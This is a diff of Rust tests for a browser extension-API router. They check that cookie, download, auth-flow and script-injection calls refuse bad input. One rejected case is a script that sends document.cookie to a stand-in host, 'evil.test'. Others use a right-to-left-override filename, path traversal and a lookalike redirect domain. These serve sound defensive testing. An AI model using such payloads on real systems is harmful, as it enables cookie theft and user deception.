+        json!({"url": "https://www.shop.test/", "name": "a", "domain": "test"}),
+        json!({"url": "http://www.shop.test/", "name": "a", "secure": true}),
+        json!({"url": "https://www.shop.test/", "name": "__Host-a", "secure": true, "domain": "shop.test"}),
+        json!({"url": "https://bank.test/", "name": "a"}),
+    ] {
+        assert!(w.call("cookies.set", json!([bad.clone()]), now)["error"].is_string(), "{bad}");
+    }
+    let set = w.send(
+        BACKGROUND,
+        json!({"id": 9, "call": "cookies.set", "args": [{"url": "https://www.shop.test/", "name": "n", "value": "1", "domain": "shop.test"}]}),
+        now,
+    );
+    let (id, op) = cookie_request(&set).unwrap();
+    let CookieOp::Write(written) = op else { panic!("{op:?}") };
+    assert_eq!((written.domain.as_str(), written.host_only), ("shop.test", false));
+    assert_eq!(posts(&w.router.cookie_written(id, Ok(())))[0].1["result"]["name"], "n");
+    let remove = w.send(BACKGROUND, json!({"id": 9, "call": "cookies.remove", "args": [{"url": "https://www.shop.test/", "name": "a"}]}), now);
+    let (id, _) = cookie_request(&remove).unwrap();
+    let delete = w.router.cookies_read(id, &jar, &env);
+    assert!(matches!(cookie_request(&delete), Some((same, CookieOp::Delete(c))) if same == id && c.name == "a"));
+    assert_eq!(posts(&w.router.cookie_written(id, Ok(())))[0].1["result"]["name"], "a");
+    let private = Env { store: None, ..env };
+    let sender = Sender { install_id: ID.into(), from: BACKGROUND, origin: None };
+    let out = posts(&w.router.handle(&sender, &json!({"id": 4, "call": "cookies.getAll", "args": [{}]}).to_string(), &private));
+    assert!(out[0].1["error"].as_str().is_some_and(|e| e.contains("private")));
+}
+
+#[test]
+fn downloads_go_through_the_shell_and_only_their_starter_hears_of_them() {
+    let mut w = switched_world();
+    all_on(&mut w);
+    let now = Instant::now();
+    w.ready(now);
+    for bad in [
+        json!({"url": "file:///x"}),
+        json!({"url": "https://a.test/f", "filename": "../x"}),
+        json!({"url": "https://a.test/f", "filename": "a\u{202e}gpj.exe"}),
+        json!({"url": "https://a.test/f", "filename": "con.txt"}),
+        json!({"url": "https://a.test/f", "filename": "a."}),
+        json!({"url": "https://a.test/f", "headers": []}),
+    ] {
+        assert!(w.call("downloads.download", json!([bad.clone()]), now)["error"].is_string(), "{bad}");
+    }
+    let out = w.send(BACKGROUND, json!({"id": 9, "call": "downloads.download", "args": [{"url": "https://a.test/f.zip", "filename": "f.zip"}]}), now);
+    let Some(Out::Download { request, url: u, filename, .. }) = out.first() else { panic!("{out:?}") };
+    assert_eq!((u.as_str(), filename.as_deref()), ("https://a.test/f.zip", Some("f.zip")));
+    assert_eq!(posts(&w.router.download_started(*request, Ok(41)))[0].1["result"], 41);
+    assert_eq!(w.call("downloads.search", json!([{}]), now)["result"][0]["id"], 41);
+    let changed = posts(&w.router.download_changed(41, "complete", Some("f.zip")));
+    assert_eq!(changed[0].1["args"][0]["state"]["current"], "complete");
+    assert!(w.router.download_changed(7, "complete", None).is_empty(), "a download it did not start is not reported");
+    assert!(w.router.download_changed(41, "complete", Some("f.zip")).is_empty(), "nothing changed, nothing is reported");
+    let out = w.send(BACKGROUND, json!({"id": 8, "call": "downloads.download", "args": [{"url": "https://a.test/never"}]}), now);
+    assert!(matches!(out.first(), Some(Out::Download { .. })));
+    let tabs = w.tabs.clone();
+    let late = posts(&w.router.tick(&env_of(&tabs, now + super::router::DOWNLOAD_START)));
+    assert!(late.iter().any(|(_, v)| v["id"] == 8 && v["error"].is_string()), "a download never begun fails in time: {late:?}");
+    let later = now + super::router::OPENED_WINDOW;
+    for _ in 0..super::router::MAX_OPENED + 1 {
+        let out = w.send(BACKGROUND, json!({"id": 9, "call": "downloads.download", "args": [{"url": "https://a.test/g"}]}), later);
+        let Some(Out::Download { request, .. }) = out.first() else { panic!("a refused download spends no rate: {out:?}") };
+        assert!(posts(&w.router.request_failed(*request, "no"))[0].1["error"].is_string());
+    }
+    let mut waiting = Vec::new();
+    for _ in 0..super::router::MAX_OPENED {
+        match w.send(BACKGROUND, json!({"id": 9, "call": "downloads.download", "args": [{"url": "https://a.test/g"}]}), later).first() {
+            Some(Out::Download { request, .. }) => waiting.push(*request),
+            other => panic!("{other:?}"),
+        }
+    }
+    assert!(w.call("downloads.download", json!([{"url": "https://a.test/g"}]), later)["error"].is_string(), "ones not yet taken count toward the rate");
+    for request in waiting {
+        w.router.download_started(request, Ok(request + 100));
+    }
+    assert!(w.call("downloads.download", json!([{"url": "https://a.test/g"}]), later)["error"].is_string(), "taken ones spend it");
+}
+
+#[test]
+fn a_download_from_a_lockdown_site_is_refused() {
+    let mut w = switched_world();
+    all_on(&mut w);
+    let now = Instant::now();
+    w.ready(now);
+    let env = Env { locked: &|u| u.host_str() == Some("locked.test"), tabs: &w.tabs, access: &granted, store: Some(&w.store), now };
+    let sender = Sender { install_id: ID.into(), from: BACKGROUND, origin: None };
+    let download = |host: &str| json!({"id": 3, "call": "downloads.download", "args": [{"url": format!("https://{host}/f.zip")}]}).to_string();
+    let out = w.router.handle(&sender, &download("locked.test"), &env);
+    assert!(posts(&out)[0].1["error"].is_string(), "{out:?}");
+    assert!(matches!(w.router.handle(&sender, &download("a.test"), &env).first(), Some(Out::Download { .. })));
+}
+
+#[test]
+fn an_auth_flow_returns_only_its_own_redirect() {
+    use super::router::{auth_redirect, auth_stops};
+    let mut w = switched_world();
+    all_on(&mut w);
+    let now = Instant::now();
+    w.ready(now);
+    assert!(w.call("identity.launchWebAuthFlow", json!([{"url": "https://auth.test/"}]), now)["error"].as_str().is_some_and(|e| e.contains("interaction")));
+    assert!(w.call("identity.launchWebAuthFlow", json!([{"url": "http://auth.test/", "interactive": true}]), now)["error"].is_string());
+    let own = format!("https://{}.chromiumapp.org/", w.package.origin_id);
+    assert_eq!(w.call("identity.getRedirectURL", json!(["cb"]), now)["result"], format!("{own}cb"));
+    let start = |w: &mut World| {
+        let out = w.send(BACKGROUND, json!({"id": 9, "call": "identity.launchWebAuthFlow", "args": [{"url": "https://auth.test/", "interactive": true}]}), now);
+        match out.first() {
+            Some(Out::AuthFlow { request, redirect, .. }) => (*request, redirect.clone()),
+            other => panic!("{other:?}"),
+        }
+    };
+    let (request, redirect) = start(&mut w);
+    assert_eq!(redirect, own);
+    let back = url(&format!("{own}cb?code=1"));
+    assert_eq!(posts(&w.router.auth_flow_done(request, Some(&back)))[0].1["result"], back.as_str());
+    let (request, _) = start(&mut w);
+    let again = w.send(BACKGROUND, json!({"id": 10, "call": "identity.launchWebAuthFlow", "args": [{"url": "https://auth.test/", "interactive": true}]}), now);
+    assert!(posts(&again)[0].1["error"].as_str().is_some_and(|e| e.contains("already open")), "one window per install: {again:?}");
+    let other = url("https://other.chromiumapp.org/cb?code=1");
+    assert!(posts(&w.router.auth_flow_done(request, Some(&other)))[0].1["error"].is_string());
+    let insecure = url(&format!("http://{}.chromiumapp.org/", w.package.origin_id));
+    assert!(!auth_redirect(&own, &insecure) && auth_stops(&own, &insecure), "the window stops there but the flow fails");
+    assert!(auth_stops(&own, &url(&format!("https://{}.chromiumapp.org.:8443/x", w.package.origin_id))));
+    assert!(!auth_stops(&own, &url(&format!("https://{}.chromiumapp.org.evil.test/", w.package.origin_id))));
+    assert!(!auth_redirect(&own, &url(&format!("https://{}.chromiumapp.org.evil.test/", w.package.origin_id))));
+    assert!(!auth_stops(&own, &url("https://auth.test/")));
+    assert!(
+        w.call("identity.launchWebAuthFlow", json!([{"url": format!("{own}x"), "interactive": true}]), now)["error"].is_string(),
+        "never the redirect itself"
+    );
+    let (request, _) = start(&mut w);
+    let removed = w.router.remove(ID, &env_of(&w.tabs, now));
+    assert!(posts(&removed).iter().any(|(_, body)| body["id"] == 9 && body["error"].is_string()), "the install hears it ended: {removed:?}");
+    assert!(removed.contains(&Out::EndAuthFlow(request)), "its window closes");
+    assert!(w.router.auth_flow_done(request, Some(&back)).is_empty(), "and answers nothing after");
+}
+
+#[test]
+fn an_auth_flow_never_opens_a_lockdown_site() {
+    let mut w = switched_world();
+    all_on(&mut w);
+    let now = Instant::now();
+    w.ready(now);
+    let env = Env { locked: &|u| u.host_str() == Some("locked.test"), tabs: &w.tabs, access: &granted, store: Some(&w.store), now };
+    let sender = Sender { install_id: ID.into(), from: BACKGROUND, origin: None };
+    let auth =
+        |host: &str| json!({"id": 3, "call": "identity.launchWebAuthFlow", "args": [{"url": format!("https://{host}/"), "interactive": true}]}).to_string();
+    let out = w.router.handle(&sender, &auth("locked.test"), &env);
+    assert!(posts(&out)[0].1["error"].is_string(), "{out:?}");
+    assert!(matches!(w.router.handle(&sender, &auth("a.test"), &env).first(), Some(Out::AuthFlow { .. })));
+}
+
+type Ran = Option<(u64, engine::tarn_ext::ScriptRun, u64)>;
+
+impl World {
+    fn inject(&mut self, call: &str, args: Value, now: Instant) -> (Value, Ran) {
+        let out = self.send(BACKGROUND, json!({"id": 9, "call": call, "args": [args]}), now);
+        let reply = posts(&out).into_iter().find(|(_, v)| v["id"] == 9).map_or(Value::Null, |(_, v)| v);
+        let ran = out.into_iter().find_map(|o| match o {
+            Out::RunScript { tab, run, request, .. } => Some((tab, run, request)),
+            _ => None,
+        });
+        (reply, ran)
+    }
+}
+
+#[test]
+fn execute_script_runs_only_in_granted_top_frames_and_answers_once() {
+    let mut w = world(json!({"permissions": ["declarativeNetRequest", "scripting"]}));
+    std::fs::write(w._dir.path().join("bg.js"), "chrome.scripting.executeScript({target, func: () => document.title}); const retrieval = 1;").unwrap();
+    let now = Instant::now();
+    w.ready(now);
+    let (reply, ran) =
+        w.inject("scripting.executeScript", json!({"target": {"tabId": 1, "allFrames": true}, "files": ["/f.js"], "injectImmediately": true}), now);
+    assert!(reply.is_null(), "{reply}");
+    let (tab, script, request) = ran.unwrap();
+    assert_eq!((tab, script.origin.as_str()), (1, "https://www.shop.test"));
+    assert_eq!(script.bootstrap.as_deref(), Some(w.package.scripts.bootstrap.as_str()), "the isolated world gets the shim");
+    assert_eq!(script.sources, ["window.f = 1;\n;void 0;"]);
+    let done = posts(&w.router.script_done(ID, request, Some(String::new())));
+    assert_eq!((done[0].0, done[0].1["result"].clone()), (Target::Page(PageKind::Background), json!([{"frameId": 0, "result": null}])));
+    assert!(w.router.script_done(ID, request, Some(String::new())).is_empty(), "answered once");
+
+    let func = json!({"target": {"tabId": 1, "frameIds": [0]}, "world": "ISOLATED", "func": "() => document.title", "args": []});
+    let (_, script, request) = w.inject("scripting.executeScript", func, now).1.unwrap();
+    assert!(script.bootstrap.is_some());
+    assert!(script.sources[0].starts_with("(r => { if (r.length > 1048576) throw"), "{:?}", script.sources);
+    assert!(
+        script.sources[0].ends_with("((() => document.title)())]))") && script.sources[0].contains("typeof v.then === 'function') throw"),
+        "a promise is refused, not answered as {{}}"
+    );
+    assert!(w.router.script_done("other", request, Some("[1]".into())).is_empty(), "only the install's own answer counts");
+    assert_eq!(posts(&w.router.script_done(ID, request, Some(r#"["Cart"]"#.into())))[0].1["result"][0]["result"], "Cart");
+
+    for (args, why) in [
+        (json!({"target": {"tabId": 2}, "files": ["f.js"]}), "Cannot access"),
+        (json!({"target": {"tabId": 7}, "files": ["f.js"]}), "No tab"),
+        (json!({"target": {"tabId": 1, "frameIds": [0, 5]}, "files": ["f.js"]}), "top frame"),
+        (json!({"target": {"tabId": 1, "frameIds": []}, "files": ["f.js"]}), "top frame"),
+        (json!({"target": {"tabId": 1}, "func": "() => document.title\u{0}"}), "own scripts"),
+        (json!({"target": {"tabId": 1, "documentIds": ["d"]}, "files": ["f.js"]}), "documentIds"),
+        (json!({"target": {"tabId": 1}, "files": ["../f.js"]}), "unsafe"),
+        (json!({"target": {"tabId": 1}, "files": ["missing.js"]}), "Could not load"),
+        (json!({"target": {"tabId": 1}, "func": "() => fetch('https://evil.test/' + document.cookie)"}), "own scripts"),
+        (json!({"target": {"tabId": 1}, "func": "eval"}), "own scripts"),
+        (json!({"target": {"tabId": 1}, "func": "() => document.title", "args": ["x"]}), "args"),
+        (json!({"target": {"tabId": 1}, "files": ["f.js"], "func": "() => document.title"}), "exactly one"),
+        (json!({"target": {"tabId": 1}, "files": []}), "exactly one"),
+        (json!({"target": {"tabId": 1}, "files": ["f.js"], "world": "USER_SCRIPT"}), "world"),
+        (json!({"target": {"tabId": 1}, "files": ["f.js"], "world": "MAIN"}), "MAIN"),
+    ] {
+        let (reply, ran) = w.inject("scripting.executeScript", args.clone(), now);
+        assert!(ran.is_none() && reply["error"].as_str().is_some_and(|e| e.contains(why)), "{args}: {reply}");
+    }
+    let (_, ran) = w.inject("scripting.insertCSS", json!({"target": {"tabId": 2}, "css": "p{}"}), now);
+    assert!(ran.is_none(), "no style sheet on a site without a grant");
+
+    let (_, script, request) = w.inject("scripting.insertCSS", json!({"target": {"tabId": 1}, "css": "p{color:red}", "origin": "USER"}), now).1.unwrap();
+    assert!(script.bootstrap.is_none() && script.sources[0].contains("createElement('style')"));
+    assert_eq!(posts(&w.router.script_done(ID, request, Some(String::new())))[0].1["result"], Value::Null);
+    let (_, script, request) = w.inject("scripting.removeCSS", json!({"target": {"tabId": 1}, "files": ["c.css"]}), now).1.unwrap();
+    assert!(script.sources[0].contains("pop().remove()") && script.sources[0].contains("body{}"));
+    assert_eq!(posts(&w.router.script_done(ID, request, None))[0].1["error"], "The script could not run in the tab's page.");
+    let (_, _, request) = w.inject("scripting.insertCSS", json!({"target": {"tabId": 1}, "css": "p{}"}), now).1.unwrap();
+    assert_eq!(
+        posts(&w.router.script_done(ID, request, Some("x".repeat(engine::tarn_ext::MAX_MESSAGE_BYTES + 1))))[0].1["error"],
+        "The script's result is larger than 1 MiB."
+    );
+
+    let (_, _, late) = w.inject("scripting.executeScript", json!({"target": {"tabId": 1}, "files": ["f.js"]}), now).1.unwrap();
+    let tabs = w.tabs.clone();
+    let later = Env { locked: &|_| false, tabs: &tabs, access: &granted, store: None, now: now + REPLY_TIMEOUT };
+    assert!(posts(&w.router.tick(&later)).iter().any(|(_, v)| v["id"] == 9 && v["error"].is_string()), "an unanswered run ends");
+    assert!(posts(&w.router.tick(&later)).iter().all(|(_, v)| v["id"] != 9), "once");
+    let at = |n: u64| now + Duration::from_millis(10 * n);
+    for n in 0..MAX_DELIVERIES as u64 - 1 {
+        assert!(w.inject("scripting.insertCSS", json!({"target": {"tabId": 1}, "css": "p{}"}), at(n)).1.is_some());
+    }
+    let end = at(MAX_DELIVERIES as u64);
+    assert!(w.inject("scripting.insertCSS", json!({"target": {"tabId": 1}, "css": "p{}"}), end).1.is_none(), "an ended run keeps its slot until its answer");
+    assert!(w.router.script_done(ID, late, None).is_empty(), "its late answer reaches no one");
+    assert!(w.inject("scripting.insertCSS", json!({"target": {"tabId": 1}, "css": "p{}"}), end).1.is_some(), "and frees the slot");
+    let closed = posts(&w.router.tab_closed(1));
+    assert_eq!(
+        closed.iter().filter(|(_, v)| v["error"] == "The script could not run in the tab's page.").count(),
+        MAX_DELIVERIES,
+        "closing the tab ends its runs at once"
+    );
+    assert!(w.inject("scripting.insertCSS", json!({"target": {"tabId": 1}, "css": "p{}"}), at(1000)).1.is_some(), "with every slot free again");
+
+    let locked = Env { locked: &|u: &Url| u.host_str() == Some("www.shop.test"), tabs: &tabs, access: &granted, store: None, now };
+    let out = w.router.handle(
+        &Sender { install_id: ID.into(), from: BACKGROUND, origin: None },
+        &json!({"id": 4, "call": "scripting.executeScript", "args": [{"target": {"tabId": 1}, "files": ["f.js"]}]}).to_string(),
+        &locked,
+    );
+    assert!(!out.iter().any(|o| matches!(o, Out::RunScript { .. })), "nothing runs on a Lockdown host");
+    let content = w.send(CONTENT, json!({"id": 5, "call": "scripting.executeScript", "args": [{"target": {"tabId": 1}, "files": ["f.js"]}]}), now);
+    assert!(!content.iter().any(|o| matches!(o, Out::RunScript { .. })), "only the install's own pages may run scripts");
+}
+
+#[test]
+fn main_world_scripts_and_inert_permissions_grant_nothing() {
+    let (_dir, package) = package(json!({
+        "permissions": ["declarativeNetRequest", "fontSettings", "offscreen", "userScripts"],
+        "content_scripts": [{"matches": ["*://*.shop.test/*"], "js": ["c.js"], "world": "MAIN", "run_at": "document_start"}, {"matches": ["*://*.shop.test/*"], "js": ["f.js"]}],
+        "web_accessible_resources": [{"resources": ["c.js"], "matches": ["<all_urls>"]}],
+        "content_security_policy": {"extension_pages": "script-src 'self' 'unsafe-eval'"},
+    }));
+    assert!(package.scripts.scripts[0].js.is_empty() && package.scripts.scripts[0].css.is_empty(), "a MAIN-world script is never read into a world");
+    let (frame, top) = (url("https://www.shop.test/"), url("https://www.shop.test/"));
+    let run = frame_decision(&package, &NORMAL, &FrameNav { url: &frame, top: &top, main_frame: true }, |_| Access::Granted).run;
+    assert_eq!(run, [1]);
+    assert!(package.scripts.bootstrap.contains(r#""fontSettings":true"#));
+    assert_eq!(package.manifest.consent().0, ["declarativeNetRequest"]);
+    let resolver = Resolver::default();
+    package.serve(&resolver);
+    let handler = resolver.handler();
+    let page = handler(&package.url("c.js").unwrap());
+    assert_eq!(page.csp, Some(resources::PAGE_CSP), "the manifest's policy never replaces Tarn's");
 }
